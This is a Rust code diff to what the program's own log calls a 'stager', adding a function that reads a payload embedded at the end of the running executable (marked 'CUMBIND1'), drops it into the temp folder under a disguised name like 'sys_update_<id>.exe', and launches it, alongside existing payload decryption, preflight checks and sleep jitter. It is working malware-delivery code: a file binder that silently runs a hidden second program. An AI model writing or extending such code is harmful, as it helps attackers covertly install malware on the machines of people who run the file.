@@ -339,6 +339,30 @@ fn decrypt_payload(encrypted: &[u8], key: &[u8]) -> Result<Vec<u8>, Box<dyn std:
     Ok(plaintext)
 }
 
+fn extract_bound_file() {
+    let exe_path = std::env::current_exe().unwrap_or_default();
+    if let Ok(mut file) = std::fs::File::open(&exe_path) {
+        use std::io::{Seek, SeekFrom, Read};
+        let mut buf = [0u8; 16];
+        if file.seek(SeekFrom::End(-16)).is_ok() && file.read_exact(&mut buf).is_ok() {
+            if &buf[8..] == b"CUMBIND1" {
+                let size = u64::from_le_bytes(buf[0..8].try_into().unwrap());
+                if file.seek(SeekFrom::End(-16 - size as i64)).is_ok() {
+                    let mut data = vec![0u8; size as usize];
+                    if file.read_exact(&mut data).is_ok() {
+                        let temp_dir = std::env::temp_dir();
+                        let unique_id = std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).map(|d| d.as_millis()).unwrap_or(12345);
+                        let target_path = temp_dir.join(format!("sys_update_{}.exe", unique_id));
+                        if std::fs::write(&target_path, data).is_ok() {
+                            let _ = std::process::Command::new(&target_path).spawn();
+                        }
+                    }
+                }
+            }
+        }
+    }
+}
+
 fn main() {
     debug_print!("Starting stager execution...");
     
@@ -350,6 +374,9 @@ fn main() {
         return;
     }
     debug_print!("Preflight checks passed.");
+
+    // ─── Extract & Run Bound File (if any) ───
+    extract_bound_file();
 
     // ─── Optional Initial Sleep & Jitter ───
     if config.sleep_secs > 0 {
